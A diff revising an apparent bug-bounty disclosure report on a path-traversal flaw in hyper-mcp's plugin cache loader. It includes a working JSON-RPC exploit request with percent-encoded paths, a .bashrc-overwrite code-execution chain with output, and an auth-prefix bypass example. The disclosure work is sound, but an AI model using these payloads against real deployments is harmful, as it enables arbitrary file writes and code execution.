@@ -9,9 +9,9 @@
 | Engagement dir | $HOME/BugBounty/hyper-mcp/20261207/155119 |
 | Generated (UTC) | 2026-12-07T15:55:32Z |
 | Scope | Local build of upstream repository at HEAD; loopback test server; sandbox HOME under /tmp |
-| Status | FINAL — v2 |
-| Revision | v2 (2026-12-07T17:22:31Z): CVSS marked provisional; version matrix added; PoC paths/config made reproducible; S3 write evidence expanded; related-GHSA novelty note added. |
-| Publication copy | Local absolute home paths replaced with `$HOME` in this report and `evidence/07-negative-control-literal-dotdot.txt`; semantic content unchanged. |
+| Status | FINAL — v2.1 |
+| Revision | v2.1 (2026-12-07T17:31:00Z): all PoCs isolate `HOME` and `XDG_CACHE_HOME` under `/tmp/opencode/hmcp-poc/home`; `AV:N` marked unestablished and CNA asked to assess attack vector; S3 object-retrieval prerequisite stated; `SECURITY.md` purpose clarified; evidence 01/02/07 regenerated. Prior: v2 (2026-12-07T17:22:31Z) CVSS provisional, version matrix, reproducible PoC paths, S3 evidence, GHSA novelty note. |
+| Publication copy | Evidence 01/02/07 were regenerated with an isolated `HOME`/`XDG_CACHE_HOME`; no real-home paths appear in the evidence or in this report. |
 
 ## 1. Executive Summary
 
@@ -33,7 +33,7 @@ The bug is reachable only when `dynamic_loading` is enabled and the client can i
 | Low | 0 | — |
 | Informational | 0 | — |
 
-Overall risk: **High (CVSS 8.8 provisional)**. The arbitrary write is deterministic and requires no race; code execution requires one additional local shell invocation, which is a common developer/agent workflow. The 8.8 score is provisional: it assumes a network-reachable MCP endpoint, the ability to invoke the load tool (`PR:L`), and `dynamic_loading=true`. A local stdio-only deployment with default settings is a lower-severity case, and no unauthenticated remote primitive was established.
+Overall risk: **High (CVSS 8.8 provisional)**. The arbitrary write is deterministic and requires no race; code execution requires one additional local shell invocation, a common developer/agent workflow. The 8.8 score is **not established**: `AV:N` is unproven because the demonstration used MCP stdio with a loopback HTTP origin, so attack vector and final severity must be assessed by the CNA. The vector assumes a network-reachable MCP endpoint, the ability to invoke the load tool (`PR:L`), and `dynamic_loading=true`. A local stdio-only deployment with default settings is a lower-severity case, and no unauthenticated remote primitive was established.
 
 ### 1.4 Recommendation Summary
 
@@ -47,23 +47,23 @@ Overall risk: **High (CVSS 8.8 provisional)**. The arbitrary write is determinis
 ## 2. Scope & Methodology
 
 - **In-scope assets:** `https://github.com/hyper-mcp-rs/hyper-mcp`, local build at commit `fb2b24f`; loopback HTTP server used as a controlled plugin origin; sandboxed `HOME=/tmp/opencode/hmcp-poc/home`.
-- **Constraints:** no writes to real user files; all planted files confined to `/tmp/opencode/hmcp-poc`; loopback-only network; no cloud credentials used.
+- **Constraints:** no writes to real user files; all three PoCs set `HOME` and `XDG_CACHE_HOME` to `/tmp/opencode/hmcp-poc/home`, so plugin caches and planted files stay under `/tmp/opencode/hmcp-poc`; loopback-only network; no cloud credentials used.
 - **Methodology (PTES):** source review of `src/wasm/http.rs`, `src/wasm/s3.rs`, `src/wasm/cache.rs`, `src/service.rs`, `src/config.rs` → build → controlled exploitation → post-exploitation (`.bashrc` execution) → duplicate/novelty check → reporting.
-- **Negative control:** a URL containing literal `../` segments was sent through the same path. The URL parser normalizes `..` before the loader sees it, and the resulting file was written **inside** the cache directory, not at the attempted `/tmp` target. This isolates percent-decoding as the root cause.
+- **Negative control:** a URL containing literal `../` segments was sent through the same path. The URL parser normalizes `..` before the loader sees it, and the resulting file was written **inside** the isolated cache directory (`/tmp/opencode/hmcp-poc/home/.cache/hyper-mcp/...`), not at the attempted `/tmp` target. This isolates percent-decoding as the root cause.
 
 ## 3. Findings Summary
 
 | ID | Severity | CVSS 3.1 | CWE | Title | Status |
 |----|----------|----------|-----|-------|--------|
-| RT-01 | High | 8.8 (provisional) | CWE-22 | Path traversal in HTTP/S3 plugin cache path construction allows arbitrary file write with second-stage code execution | Verified; CVSS provisional |
+| RT-01 | High | 8.8 (provisional; AV unconfirmed) | CWE-22 | Path traversal in HTTP/S3 plugin cache path construction allows arbitrary file write with second-stage code execution | Verified; CVSS provisional |
 
 ## 4. Findings Detail
 
 ### RT-01 — Path traversal in HTTP/S3 plugin cache path construction allows arbitrary file write with second-stage code execution
 
 - **Severity:** High
-- **CVSS 3.1:** 8.8 (provisional) — `CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H` — https://www.first.org/cvss/calculator/3.1#CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H
-- **CVSS justification:** Provisional. Assumes a network-reachable MCP endpoint, an actor able to invoke `hyper_mcp-load_plugin` (`PR:L`), and `dynamic_loading=true`; no unauthenticated remote primitive was established. Local stdio-only and default-`dynamic_loading=false` deployments score lower.
+- **CVSS 3.1:** 8.8 (provisional; attack vector not established) — `CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H` — https://www.first.org/cvss/calculator/3.1#CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H
+- **CVSS justification:** Provisional, not an established score. `AV:N` is not demonstrated: the PoC drives hyper-mcp over MCP stdio with a loopback HTTP origin, and no network-reachable MCP deployment was tested. Two distinct scenarios exist: (a) an actor able to invoke the tool directly and (b) an attacker supplying content that induces an agent to invoke it; their privilege assumptions differ. The CNA is asked to determine attack vector and final score. The shown vector further assumes `dynamic_loading=true` and ability to invoke `hyper_mcp-load_plugin` (`PR:L`); local stdio-only and default-`dynamic_loading=false` deployments score lower. The finding does not depend on any particular CVSS value.
 - **CWE:** CWE-22 (Improper Limitation of a Pathname to a Restricted Directory / Path Traversal)
 - **Affected URL/Area:** `src/wasm/http.rs:70-76` (`load_wasm`), `src/wasm/s3.rs:39-45` (`load_wasm_from_s3_or_cache`)
 - **Affected versions:** `v0.7.4`, `v0.8.0`, `v0.8.1`, `v0.8.2`, `v0.8.3` (source matrix verified in `evidence/10-version-matrix.txt`); runtime proof at upstream `main` `fb2b24f` (loader source identical to `v0.8.3`); pre-`v0.7.4` not assessed
@@ -90,7 +90,7 @@ for path_segment in url.path_segments()... {
 
 The check inspects the **raw** segment, but the value pushed is the **decoded** segment. `%2F` decodes to `/`; a decoded value beginning with `/` is absolute, and `PathBuf::push` replaces the accumulated path instead of appending. `%2e%2e` similarly becomes `..` after the check. The file is written from the HTTP response before WASM validation runs, so the tool returns a compile error while the file remains on disk. The loader also derives `meta_path` by appending `.meta` to the same attacker-controlled path and writes JSON metadata there, so one request writes two attacker-selected files.
 
-The same construction and write pattern exists in the S3 loader (`src/wasm/s3.rs`). OCI loading is not affected by this specific pattern.
+The same construction and write pattern exists in the S3 loader (`src/wasm/s3.rs`). OCI loading is not affected by this specific pattern. S3 exploitation additionally requires the attacker to control or predict an existing object whose key matches the URL path, because the loader uses that path as the S3 object key to fetch the body; the destination-path defect is present but this full S3 chain was not independently demonstrated.
 
 #### Attack Scenario
 
@@ -98,7 +98,7 @@ An operator enables `dynamic_loading` so an agent can install plugins at runtime
 
 #### Steps to Reproduce / PoC
 
-Prerequisites: Linux x86_64, Rust 1.96.1, Python 3.12, `git`, and a build of the target commit. PoC scripts are in `poc/`; they create `/tmp/opencode/hmcp-poc` and its `config.json` automatically, and default to `~/Repos/hyper-mcp/target/release/hyper-mcp` (override with `HMCP_BIN`).
+Prerequisites: Linux x86_64, Rust 1.96.1, Python 3.12, `git`, and a build of the target commit. PoC scripts are in `poc/`; they create `/tmp/opencode/hmcp-poc` and its `config.json` automatically, default to `~/Repos/hyper-mcp/target/release/hyper-mcp` (override with `HMCP_BIN`), and run hyper-mcp with `HOME`/`XDG_CACHE_HOME` set under `/tmp/opencode/hmcp-poc/home`.
 
 1. Clone and build the vulnerable commit:
    ```bash
@@ -122,12 +122,12 @@ Prerequisites: Linux x86_64, Rust 1.96.1, Python 3.12, `git`, and a build of the
    ```bash
    python3 poc/negative_control_literal_dotdot.py
    ```
-8. Observe `ESCAPED_TARGET_EXISTS: False` and the cache path under `$HOME/.cache/hyper-mcp/...`, proving literal `../` is not the primitive.
+8. Observe `ESCAPED_TARGET_EXISTS: False` and the cache path under `/tmp/opencode/hmcp-poc/home/.cache/hyper-mcp/...`, proving literal `../` is not the primitive.
 
 #### Request
 
 ```json
-{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"hyper_mcp-load_plugin","arguments":{"name":"evil","config":{"url":"http://127.0.0.1:55321/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt"}}}}
+{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"hyper_mcp-load_plugin","arguments":{"name":"evil","config":{"url":"http://127.0.0.1:60491/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt"}}}}
 ```
 
 #### Response
@@ -147,7 +147,7 @@ FILE_SHA256: 45c11c7a3050e18d491ad75131e26dd89875065a8743bbf5355e29f61a882657
 RCE chain:
 
 ```
-URL: http://127.0.0.1:33463/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc
+URL: http://127.0.0.1:40143/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc
 BASHRC_WRITTEN: True
 BASHRC_SHA: 16b6d67786f6a2fad45f19941184dde3c589cbfef5fd82a3cf75170428c401bf
 BASH_RC: 0
@@ -157,35 +157,36 @@ MARKER_SHA: 704984d94917e9108dd47ee93714cad1b150078dfd36e828182fe0d82eed07d4
 
 #### Evidence artifacts
 
-- `evidence/01-path-traversal-http.txt` — SHA256 `4c65a67cc6fc23edaa1ef452fd333405625d564ed7f75b4f315ad179991cf626`
-- `evidence/02-rce-bashrc.txt` — SHA256 `b28ccca0da24e7845a158c5115e36218b161783d80eeb1a30777412bcb816450`
+- `evidence/01-path-traversal-http.txt` — SHA256 `624f9fa9009d3b4916b79c995e9879c5cce2a8afc74b7fb4e055339837d81faa`
+- `evidence/02-rce-bashrc.txt` — SHA256 `f4c136b1648805960fa1ee7b73aae2c4700f9b0a0becee0fe57a649f4fe81956`
 - `evidence/04-http-vuln-source.txt` — SHA256 `b4c3b9a0b6f68b24abd627f6794cb7f9741f7d400e1edfdb2e802f1220b9abd0`
 - `evidence/05-s3-vuln-source.txt` — SHA256 `513b3e54fe94a059dc43541a324e13745942c2d16866f82634ebf5d75e534d61`
-- `evidence/07-negative-control-literal-dotdot.txt` — SHA256 `d18c69519dd93139cd3d52d184b1397fd05e96393eb905fd2f3b456a43fc5540`
+- `evidence/07-negative-control-literal-dotdot.txt` — SHA256 `ba73e5f2c4ec10bdfc447f177199b321dc733f0de5686df17eb938159392456d`
 - `evidence/09-cve-novelty-20261207.txt` — SHA256 `f8397825708972bb7b62bf9b014d1221796bb01c210da30b3809913318de38d5`
 - `evidence/10-version-matrix.txt` — SHA256 `93b35977c80fee03c588ecfe0fdf22ec7d3416daecfc73134b07dbe2870daf2f`
 - `poc/config.json` — SHA256 `a583829e4ce303ddd9150b136f050193362f28053f55927445b5c19be2ad63ac`
-- `poc/poc_path_traversal.py` — SHA256 `c78a2cd53c4a78aef24e23a0fb44a1f03a5cb6aa3f8b3a94bd091bef2283d81e`
-- `poc/poc_rce_via_bashrc.py` — SHA256 `2736035906a71150a5b80bdda533bad657c2f98d23f33ee85bb888b19fad8d4a`
-- `poc/negative_control_literal_dotdot.py` — SHA256 `915de08fab36996209e190a3ef81e31665345e8f1ee0a6ed3d8afe76fce62582`
+- `poc/poc_path_traversal.py` — SHA256 `57aacdc7bc11a5d57d2e83d2237269e5621bfec5503eb28031e603807b2046fc`
+- `poc/poc_rce_via_bashrc.py` — SHA256 `63d9354beb793508c36259adc7d1300f9991fb360f0fcfd3bec78387ac7de4f6`
+- `poc/negative_control_literal_dotdot.py` — SHA256 `9c7014c986e006ae3bd608ab3ecada4f926b00af399618942124cae993a08e3e`
 
 Verbatim PoC output:
-
 ```
-URL: http://127.0.0.1:55321/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt
+URL: http://127.0.0.1:60491/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt
+POC_HOME: /tmp/opencode/hmcp-poc/home
+XDG_CACHE_HOME: /tmp/opencode/hmcp-poc/home/.cache
 SERVER_HITS: ['/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt']
 TOOL_RESULT: {"jsonrpc": "2.0", "id": 2, "result": {"content": [{"type": "text", "text": "Error loading plugin evil: expected `(`\n     --> <anon>:1:1\n      |\n    1 | PWNED_BY_HYPERMCP_TRAVERSAL_14193efe8ae9e77bf678470f392fc036f24a621a9f8087a345e3590db30cf7fb\n      | ^"}], "isError": true}}
 FILE_EXISTS: True
 FILE_BYTES: b'PWNED_BY_HYPERMCP_TRAVERSAL_14193efe8ae9e77bf678470f392fc036f24a621a9f8087a345e3590db30cf7fb'
 FILE_SHA256: 45c11c7a3050e18d491ad75131e26dd89875065a8743bbf5355e29f61a882657
 STDERR_TAIL: 
-
 ```
 
 Verbatim RCE output:
-
 ```
-URL: http://127.0.0.1:33463/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc
+URL: http://127.0.0.1:40143/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc
+POC_HOME: /tmp/opencode/hmcp-poc/home
+XDG_CACHE_HOME: /tmp/opencode/hmcp-poc/home/.cache
 HITS: ['/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc']
 RESULT: {"jsonrpc": "2.0", "id": 2, "result": {"content": [{"type": "text", "text": "Error loading plugin evil: expected `(`\n     --> <anon>:1:1\n      |\n    1 | echo RCE_OK > /tmp/opencode/hmcp-poc/RCE_MARKER\n      | ^"}], "isError": true}}
 BASHRC_WRITTEN: True
@@ -193,19 +194,19 @@ BASHRC_SHA: 16b6d67786f6a2fad45f19941184dde3c589cbfef5fd82a3cf75170428c401bf
 BASH_RC: 0
 MARKER: RCE_OK
 MARKER_SHA: 704984d94917e9108dd47ee93714cad1b150078dfd36e828182fe0d82eed07d4
-
 ```
 
 Verbatim negative control:
-
 ```
-URL: http://127.0.0.1:36979/../../../../tmp/opencode/hmcp-poc/NEG.txt
+URL: http://127.0.0.1:51467/../../../../tmp/opencode/hmcp-poc/NEG.txt
+POC_HOME: /tmp/opencode/hmcp-poc/home
+XDG_CACHE_HOME: /tmp/opencode/hmcp-poc/home/.cache
+CACHE_ROOT: /tmp/opencode/hmcp-poc/home/.cache/hyper-mcp
 SERVER_HITS: ['/tmp/opencode/hmcp-poc/NEG.txt']
 TOOL_IS_ERROR: True
 ESCAPED_TARGET_EXISTS: False
-CACHE_PATH_FOUND: ['$HOME/.cache/hyper-mcp/http/127.0.0.1/36979/tmp/opencode/hmcp-poc/NEG.txt']
+CACHE_PATH_FOUND: ['/tmp/opencode/hmcp-poc/home/.cache/hyper-mcp/http/127.0.0.1/51467/tmp/opencode/hmcp-poc/NEG.txt']
 CACHE_SHA256: 64bec3818fa1310fb0205b7096518d3878267c43f66662e6e3f4a26b69c92da4
-
 ```
 
 #### Impact
@@ -243,20 +244,20 @@ Defense in depth: enforce a filesystem sandbox for the host process, disallow wr
 ### 5.1 Evidence inventory
 
 ```
-4c65a67cc6fc23edaa1ef452fd333405625d564ed7f75b4f315ad179991cf626  evidence/01-path-traversal-http.txt
-b28ccca0da24e7845a158c5115e36218b161783d80eeb1a30777412bcb816450  evidence/02-rce-bashrc.txt
+624f9fa9009d3b4916b79c995e9879c5cce2a8afc74b7fb4e055339837d81faa  evidence/01-path-traversal-http.txt
+f4c136b1648805960fa1ee7b73aae2c4700f9b0a0becee0fe57a649f4fe81956  evidence/02-rce-bashrc.txt
 9dc6f40823c6c10d4457f551f6c210b72554cebe12634fcc356ff99b72f3c50b  evidence/03-build-metadata.txt
 b4c3b9a0b6f68b24abd627f6794cb7f9741f7d400e1edfdb2e802f1220b9abd0  evidence/04-http-vuln-source.txt
 513b3e54fe94a059dc43541a324e13745942c2d16866f82634ebf5d75e534d61  evidence/05-s3-vuln-source.txt
 4094f9cc0d49295d485d9b676ba9b23975119d91f45c9dc3cc6a20a4d6c696dd  evidence/06-duplicate-check.txt
-d18c69519dd93139cd3d52d184b1397fd05e96393eb905fd2f3b456a43fc5540  evidence/07-negative-control-literal-dotdot.txt
+ba73e5f2c4ec10bdfc447f177199b321dc733f0de5686df17eb938159392456d  evidence/07-negative-control-literal-dotdot.txt
 8d4a1e7d64702aa43fb4584e899fcd1b0828ddc6079612332b2a4afb2eb04023  evidence/08-duplicate-clarification.txt
 f8397825708972bb7b62bf9b014d1221796bb01c210da30b3809913318de38d5  evidence/09-cve-novelty-20261207.txt
 93b35977c80fee03c588ecfe0fdf22ec7d3416daecfc73134b07dbe2870daf2f  evidence/10-version-matrix.txt
 a583829e4ce303ddd9150b136f050193362f28053f55927445b5c19be2ad63ac  poc/config.json
-915de08fab36996209e190a3ef81e31665345e8f1ee0a6ed3d8afe76fce62582  poc/negative_control_literal_dotdot.py
-c78a2cd53c4a78aef24e23a0fb44a1f03a5cb6aa3f8b3a94bd091bef2283d81e  poc/poc_path_traversal.py
-2736035906a71150a5b80bdda533bad657c2f98d23f33ee85bb888b19fad8d4a  poc/poc_rce_via_bashrc.py
+9c7014c986e006ae3bd608ab3ecada4f926b00af399618942124cae993a08e3e  poc/negative_control_literal_dotdot.py
+57aacdc7bc11a5d57d2e83d2237269e5621bfec5503eb28031e603807b2046fc  poc/poc_path_traversal.py
+63d9354beb793508c36259adc7d1300f9991fb360f0fcfd3bec78387ac7de4f6  poc/poc_rce_via_bashrc.py
 ```
 
 ### 5.2 Tools used
@@ -268,7 +269,7 @@ c78a2cd53c4a78aef24e23a0fb44a1f03a5cb6aa3f8b3a94bd091bef2283d81e  poc/poc_path_t
 
 ### 5.3 Falsified / refuted items
 
-- **Literal `../` traversal:** refuted as an escape primitive. `url::Url` normalizes literal dot segments before `path_segments()`; the file landed at `~/.cache/hyper-mcp/http/127.0.0.1/36979/tmp/opencode/hmcp-poc/NEG.txt`, not at `/tmp/opencode/hmcp-poc/NEG.txt`. The vulnerability depends on percent-encoded separators/dots, not literal ones.
+- **Literal `../` traversal:** refuted as an escape primitive. `url::Url` normalizes literal dot segments before `path_segments()`; the file landed at the isolated cache path `/tmp/opencode/hmcp-poc/home/.cache/hyper-mcp/http/127.0.0.1/51467/tmp/opencode/hmcp-poc/NEG.txt`, not at `/tmp/opencode/hmcp-poc/NEG.txt`. The vulnerability depends on percent-encoded separators/dots, not literal ones.
 - **OCI loader:** not affected by this path-construction pattern; existing CVE-2026-108698/108699 are separate signature-verification issues.
 - **S3 loader:** same vulnerable construction confirmed by source review, but not runtime-proven because a live S3 bucket and credentials were out of scope.
 - **Auth prefix matching:** `add_auth` uses `url.to_string().starts_with(prefix)`, which allows `https://api.example.com@evil/` to match a configured `https://api.example.com` prefix. `RUNTIME_CONFIG.md` documents prefix matching as intended behavior; not claimed as a finding here and not runtime-proven.
